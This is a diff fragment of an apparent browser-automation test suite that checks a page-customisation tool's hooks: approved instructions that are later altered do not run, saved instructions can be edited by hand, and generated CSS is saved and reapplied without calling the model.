+    await visit.goto(url);
+    await quiet();
+    check('instructions changed after approval never run', fake.stats.chat === beforeTamper);
+    await removeHooks();
+    // Its name never stands in for a skill of that name, and its text can be edited without the model.
+    await ask('Exactly {"event":"both","action":"run","name":"Translate","instructions":"translate the heading"}');
+    await saveHook();
+    await hookList.getByText('Translate', { exact: true }).waitFor();
+    const beforeEdit = fake.stats.chat;
+    await skillAction('Edit');
+    check('editing shows the saved instructions', await editor.inputValue('#hook-do') === 'translate the heading' && await editor.innerText('#hook-chips') === '');
+    await editor.fill('#hook-do', ' ');
+    check('empty instructions cannot be saved', await editor.isDisabled('#hook-create'));
+    await editor.fill('#hook-do', 'read the heading');
+    await saveHook();
+    check('instructions can be changed by hand without a model', fake.stats.chat === beforeEdit && (await getHooks())[0].instructions === 'read the heading' &&
+      (await getHooks())[0].enabled);
+    await removeHooks();
+    await editor.click('#nav-chat');
+    await editor.fill('#input', '/hook Use larger paragraphs');
+    await editor.click('#send');
+    await editor.waitForSelector('#style-editor[open]');
+    check('a look asked for in Chat shows its CSS and saves nothing yet', (await editor.inputValue('#style-css')).includes('22px') && !(await stored()).length);
+    await editor.click('#style-save');
+    await editor.locator('#style-list strong').waitFor();
     const styledCalls = fake.stats.chat;
     await visit.goto(url);
     check('compiled CSS reapplies with no model on future visits', !!(await until(async () =>
